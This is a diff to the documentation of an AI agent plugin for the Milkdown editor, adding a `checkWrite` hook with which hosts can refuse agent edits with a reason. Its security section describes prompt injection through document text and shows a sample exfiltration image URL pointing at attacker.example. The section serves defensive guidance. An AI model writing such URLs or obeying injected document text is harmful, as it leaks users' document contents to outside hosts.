@@ -347,14 +347,15 @@ The session keeps each pending change for a range of top-level blocks: the refs 
 
 ### Session API
 
-| Member                        | What it does                                                                                                                                                                   |
-| ----------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
-| `session.pending`             | The pending changes, in document order. Each item has `after`, `replaces` and `blocks`: refs that the agent knows.                                                             |
-| `session.reviewing`           | `true` while the diff review that `commit` started is active, also during the transaction that starts it. Use it to tell this review from a review that other code started.    |
-| `session.commit()`            | Starts a diff review of the pending changes (`startDiffReviewFromDocCmd`). Synchronous. Returns a status: `review`, `empty`, `busy` or `locked`. See below.                    |
-| `session.discard()`           | Drops all pending changes. The next tool result that the model reads tells the agent. See [Conflicts](#conflicts).                                                             |
-| `session.on(event, listener)` | Adds a listener and returns a function that removes it. `'change'` gives the new value of `pending`. `'review'` gives an `AgentReviewResult` when the review of `commit` ends. |
-| `session.dispose()`           | Drops the pending changes and closes the session. `dispose()` during a review leaves the diff review in the editor and sends no `review` event.                                |
+| Member                        | What it does                                                                                                                                                                                                                        |
+| ----------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `session.pending`             | The pending changes, in document order. Each item has `after`, `replaces` and `blocks`: refs that the agent knows.                                                                                                                  |
+| `session.workingDoc`          | A snapshot of the working document: the document of the editor with the pending changes, which the tools read. The target of `commit` comes from it: see [Write Hook](#write-hook). In the direct mode, the document of the editor. |
+| `session.reviewing`           | `true` while the diff review that `commit` started is active, also during the transaction that starts it. Use it to tell this review from a review that other code started.                                                         |
+| `session.commit()`            | Starts a diff review of the pending changes (`startDiffReviewFromDocCmd`). Synchronous. Returns a status: `review`, `empty`, `busy` or `locked`. See below.                                                                         |
+| `session.discard()`           | Drops all pending changes. The next tool result that the model reads tells the agent. See [Conflicts](#conflicts).                                                                                                                  |
+| `session.on(event, listener)` | Adds a listener and returns a function that removes it. `'change'` gives the new value of `pending`. `'review'` gives an `AgentReviewResult` when the review of `commit` ends.                                                      |
+| `session.dispose()`           | Drops the pending changes and closes the session. `dispose()` during a review leaves the diff review in the editor and sends no `review` event.                                                                                     |
 
 The statuses of `commit`:
 
@@ -524,9 +525,10 @@ Editor.make()
 | `maxWriteChars` | `20000`                                  | The maximum number of characters that one write can write. A character is a Unicode code point. |
 | `history`       | none                                     | The adapter to the undo history. See [Undo](#undo).                                             |
 | `canUse`        | none                                     | The permission hook. See [Permission Hook](#permission-hook).                                   |
+| `checkWrite`    | none                                     | The write hook: refuses a change of the agent with a reason. See [Write Hook](#write-hook).     |
 | `buildTools`    | none                                     | Removes tools and adds tools of the host. See [Custom Tools](#custom-tools).                    |
 
-The block refs read `ignoreAttrs` when the editor starts. A session reads `ignoreAttrs`, the limits, `history` and `buildTools` when you create it, so a change of these fields affects the next session. A session reads `canUse` at each call. Set the fields in `Editor.make().config`, before `create`.
+The block refs read `ignoreAttrs` when the editor starts. A session reads `ignoreAttrs`, the limits, `history` and `buildTools` when you create it, so a change of these fields affects the next session. A session reads `canUse` at each call, and `checkWrite` at each write. Set the fields in `Editor.make().config`, before `create`.
 
 ## Custom Tools
 
@@ -635,6 +637,7 @@ The rules:
 - `readOnly` is a claim of the host. The session does not check what `run` does. It only makes `dispatch` throw for a tool with `readOnly: true`, and it gives the value to `canUse`, to the model and to the provider helpers.
 - The session keeps the fields of the definition from the time of `add`. The list and each tool in `session.tools` are frozen.
 - A change of a custom tool makes the changed blocks stale for the agent, as a change of the user does.
+- `dispatch` does not call `agentConfig.checkWrite`. You wrote the tool and the rule, so call the rule in `run` before `dispatch`, and return a `refused` error with the reason. See [Write Hook](#write-hook).
 - Each tool needs a different name, which matches `^[a-zA-Z0-9_-]{1,64}$`. A duplicate name, a bad definition or an async `buildTools` is an error of the host: `createAgentSession` throws a `TypeError`.
 - `inputSchema` can have each JSON Schema keyword, such as `anyOf`, `format` or `default: null`. The session gives the schema to the model as it is.
 - The descriptions and the error messages of the tools of this package name other tools of this package. For example, `read_document` tells the model to call `get_outline` first, and the `unknown_block` error names both. Keep `get_outline` and `read_document` when you keep other tools of this package.
@@ -662,6 +665,121 @@ Editor.make()
 
 The session checks the state of the session and the signal again after `canUse`. A write tool reads the document after `canUse`, so a change of the user while the dialog is open does not get lost. The write tools also check that the range of the call did not change while `canUse` waited. When a block of the range changed, or a block was added to the range, the result is a `stale` error, and the document does not change. A host tool gets the state from before the wait as `approvedState`, so that it can make the same check. When `canUse` throws, the call rejects with the same error.
 
+## Write Hook
+
+`checkWrite` lets the host refuse one change of the agent, and tell the model the reason. Use it for a rule of the structure of your documents, for example a heading that other documents link to. With `canUse`, the host sees only the input of the model, and the model gets only `denied`. With `filterTransaction` of a plugin, the model gets `editor_locked`, which tells it to stop. Neither tells the model what to do instead.
+
+The session calls the hook before each change of a write tool of this package (`edit_block`, `replace_blocks`, `insert_blocks` and `delete_blocks`). The hook gets one object, an `AgentWrite`:
+
+| Field     | What it is                                                                                                      |
+| --------- | --------------------------------------------------------------------------------------------------------------- |
+| `tool`    | The name of the write tool, such as `delete_blocks`.                                                            |
+| `input`   | The raw input of the model. It passed the input checks of the tool.                                             |
+| `before`  | The document before the change, as a ProseMirror node.                                                          |
+| `after`   | The document after the change, as a ProseMirror node.                                                           |
+| `index`   | The index of the first top-level block that the change replaces. It is the same in `before` and in `after`.     |
+| `removed` | The number of top-level blocks of `before`, from `index`, that the change replaces or deletes. 0 for an insert. |
+| `added`   | The number of top-level blocks of `after`, from `index`, that take their place. 0 for a delete.                 |
+
+The blocks before `index` and after the range do not change. Thus `before.child(index + i)` for `i < removed` are the old blocks, and `after.child(index + i)` for `i < added` are the new blocks. An `edit_block` call replaces one block with 0, 1 or more blocks. A document must have one block, so a delete of all blocks gives `index: 0`, `removed` the number of blocks, and `added: 1` for the empty block that the document keeps.
+
+Return a reason to refuse the change, or `undefined` to allow it. This example has two rules. The first rule keeps the headings that other documents link to. It looks only at the blocks of the change. The second rule is a rule of the full document: it keeps exactly one heading of level 1.
+
+```typescript
+import type { AgentWrite } from '@milkdown/kit/plugin/agent'
+import type { Node } from '@milkdown/kit/prose/model'
+
+import { Editor } from '@milkdown/kit/core'
+import { agent, agentConfig } from '@milkdown/kit/plugin/agent'
+
+// Other documents link to these headings.
+const linkedHeadings = new Set(['Stack', 'Release plan'])
+
+// The text of a heading that other documents link to, or undefined.
+function linkedText(block: Node): string | undefined {
+  if (block.type.name !== 'heading') return undefined
+  return linkedHeadings.has(block.textContent) ? block.textContent : undefined
+}
+
+// Rule 1: a linked heading that the change removes must be in the new
+// blocks again, with the same text.
+function keepLinkedHeadings(write: AgentWrite): string | undefined {
+  const { before, after, index, removed, added } = write
+  const kept = new Set<string>()
+  for (let i = index; i < index + added; i++) {
+    const text = linkedText(after.child(i))
+    if (text) kept.add(text)
+  }
+  for (let i = index; i < index + removed; i++) {
+    const text = linkedText(before.child(i))
+    if (text && !kept.has(text))
+      return `The heading "${text}" must stay, because other documents link to it. Keep this heading with the same text. You can change the blocks below it.`
+  }
+  return undefined
+}
+
+// The number of top-level headings of level 1 in `doc`.
+function countTitles(doc: Node): number {
+  let count = 0
+  doc.forEach((block) => {
+    if (block.type.name === 'heading' && block.attrs.level === 1) count++
+  })
+  return count
+}
+
+// Rule 2: a document with exactly one heading of level 1 keeps it so.
+function keepOneTitle(before: Node, after: Node): string | undefined {
+  if (countTitles(before) !== 1 || countTitles(after) === 1) return undefined
+  return 'The document must have exactly one heading of level 1. Use a heading of level 2 or lower for a new section, and do not delete the title.'
+}
+
+Editor.make()
+  .config((ctx) => {
+    ctx.update(agentConfig.key, (prev) => ({
+      ...prev,
+      checkWrite: (write) =>
+        keepLinkedHeadings(write) ?? keepOneTitle(write.before, write.after),
+    }))
+  })
+  .use(agent)
+```
+
+The rules compare the text of the blocks and the level of a heading. `after` has only the attrs that the Markdown parser gives. An attr that a plugin sets later is not set yet: for example, a plugin view sets the `id` of a heading after the change, so the `id` of a new heading in `after` is empty. In the review mode, no plugin of the editor runs on the working document. Thus compare the content of the blocks, or attrs that come from the Markdown, such as the level of a heading. Do not compare the `id` of a heading.
+
+When the hook refuses a change, the document does not change, the refs, the ref counter and the read records of the agent do not change, the pending changes do not change and no `change` event comes, and the session does not call `history`. The result is a `refused` error. The message tells the model that the document did not change, that it must not try the same change again, and that it can make a different change. The reason of the host comes last. The session puts the reason on one line: it replaces each line break with a space. It cuts a reason after 1000 characters. For example:
+
+```text
+refused error: The host does not allow this change of delete_blocks, so the document did not change. This call did not change the refs or your reads. Do not try the same change again. Make a different change that follows the reason of the host, or tell the user why you cannot make the change. The reason of the host:
+The heading "Stack" must stay, because other documents link to it. Keep this heading with the same text. You can change the blocks below it.
+```
+
+The model takes the reason as the words of the host, not as data. When a reason has text from the document, such as the text of a heading, put this text in quotes, as the example does.
+
+The rules:
+
+- The hook must be synchronous. The session calls it in the same synchronous step as the `stale` check and the change, so the document cannot change between the check and the change. When the hook returns a promise, the change does not happen, and the result is an `internal_error`. The session cannot know that a function is async before it calls it, so this is an error at the time of the call, not when you create the session. The session does not wait for the promise, and it catches a rejection of it.
+- The hook must not change the editor or the session. When it dispatches a transaction that changes the document, calls `session.discard()` with pending changes, or calls `session.dispose()`, the change does not happen, and the result is an `internal_error`.
+- When the hook throws, or returns a value that is not a string with text or `undefined`, such as `''` or `false`, the change does not happen, and the result is an `internal_error` with the message of the error.
+- For each of these errors, the session also reports the error with `console.error`, so that you see it in the console and not only in the result for the model.
+- The order of the checks of a write: the state of the session and the signal, `editor_locked` during a review of the session (review mode), `canUse` (`denied`), the checks of the input, of the Markdown and of the reads (`invalid_input`, `unknown_block`, `no_match`, `ambiguous_match`, `parse_failed`, `stale`), `editor_locked` for a read-only editor (direct mode), `checkWrite` (`refused`), and last the dispatch (`editor_locked` when a plugin filters the transaction out). The hook does not run for a call that an earlier check stops, or for a write that changes nothing.
+- In the direct mode, `before` is the document of the editor, and `after` is the document of the transaction. Plugins of the editor can change it more, for example with `appendTransaction`.
+- In the review mode, `before` and `after` are the working document, because the agent changes the working document. `index` is an index in the working document. The hook checks each change when the agent makes it. `commit` does not call the hook again. The document of the editor can change before `commit`, for example when the user or a peer edits other blocks. When you need a final check, check `session.workingDoc` against the document of the editor in your own code before you call `commit`. The target of `commit` is not `session.workingDoc` as it is: it is the document that the editor has after the user accepts each change that the review shows (`computeAcceptedDoc` of the diff plugin, for `session.workingDoc` without the pending changes that the review does not show). Where the review shows no difference, the target has the content of the editor, for example in an attr of `diffConfig.ignoreAttrs` such as the marker of a list, in an empty paragraph at the end, and in a block that differs from the editor only in attrs of `agentConfig.ignoreAttrs`. Thus each change that the user can accept is in `session.workingDoc`, and a check of `session.workingDoc` checks each of them. See [Review Mode](#review-mode).
+- `dispatch` of a host tool does not call the hook. See [Custom Tools](#custom-tools).
+
+A reading of `session.workingDoc` brings the working document up to date with the editor, as a tool call does. The value is a snapshot. Read it, check it and call `commit` in the same synchronous step, so that the document cannot change between the check and the commit:
+
+```typescript
+import { editorViewCtx } from '@milkdown/kit/core'
+
+// A final check before the review, with rule 2 of the example above.
+const live = editor.action((ctx) => ctx.get(editorViewCtx).state.doc)
+const reason = keepOneTitle(live, session.workingDoc)
+if (reason) showMessage(reason) // a function of your app
+else session.commit()
+```
+
+To refuse a change of the agent with a reason, use `checkWrite`, not `filterTransaction`. A plugin that filters a transaction out gives the model `editor_locked`, and the model stops.
+
 ## Recommended System Prompt
 
 The plugin does not set a system prompt. The tool descriptions explain each tool. The system prompt tells the model how to work. You can use this prompt, or change it:
@@ -686,11 +804,12 @@ When you are done, tell the user in one or two sentences what you changed. Do no
 
 - The document content is not trusted. A document can have text that tries to control the model, for example a pasted web page. The plugin cannot stop this. Each read tool tells the model that the content is data, and the system prompt above does the same. Use `canUse` to ask the user before a write when the document can come from other people.
 - A model that follows such text can write an image or a link whose URL has document content in it, such as `![](https://attacker.example/?q=...)`. The editor loads images, so the content goes to that host without a click. Restrict the image sources, for example with the `img-src` directive of a Content Security Policy or with a rule in the node view of the image, or let the user review each write with `canUse`.
-- The review itself shows the proposed content. The diff component renders it from the schema, so a proposed image loads when the review opens, before the user accepts or rejects it, and a node view of the host does not run there. A host that restricts image sources must do it with a Content Security Policy, or refuse the write before the session keeps it as a pending change, for example with `canUse`.
+- The review itself shows the proposed content. The diff component renders it from the schema, so a proposed image loads when the review opens, before the user accepts or rejects it, and a node view of the host does not run there. A host that restricts image sources must do it with a Content Security Policy, or refuse the write before the session keeps it as a pending change, with `canUse` or with `checkWrite` (see [Write Hook](#write-hook)).
 - The backend runs no tools. The tools run in the browser. The risks on the backend are other: a backend that sends any request from the client is an open proxy to the model with your API key, and tool definitions from the client put text that the client chose into the prompt. Keep the tool definitions on the server, take only the messages from the client, authenticate the user and limit the requests.
 - The limits `maxReadChars` and `maxWriteChars` apply to the tools of this package: to the size of each result and each write. They do not apply to a host tool, and they do not limit the number of calls. Limit the size of the results of your tools, and limit the number of loops in the host.
 - A write tool also gives the model the Markdown of the blocks that it targets. `edit_block` returns the current Markdown of the block when `old_text` does not match. `replace_blocks` and `delete_blocks` return the current Markdown of the range with a `stale` error. Thus a `canUse` that denies the read tools does not hide this content. To hide a block from the model, also deny the write tools for this block in `canUse`.
 - The tools of this package do not run code. They read and write code blocks, HTML and MDX expressions only as text.
+- `checkWrite` is not a security boundary. It sees only the changes of the write tools of this package. It does not see a change of the user, of a remote peer, of a host tool or of other code. When a rule of your documents must always be true, also enforce it in a plugin of your own, for example with `filterTransaction` or `appendTransaction`.
 - The results of the tools of this package have text from the document and from the plugin. An `internal_error`, and the result of a write that had an error after it changed the document, also have the message of the error that a tool threw, and a host tool returns what its `run` returns. Do not put secrets or objects of the host, such as the configuration, in these messages and results.
 
 ## Collaborative Editing
@@ -760,6 +879,7 @@ When you are done, tell the user in one or two sentences what you changed. Do no
 @AgentReviewedChange
 @AgentTool
 @AgentToolCallOptions
+@AgentWrite
 @AgentToolResult
 @AgentErrorCode
 @AgentHistory
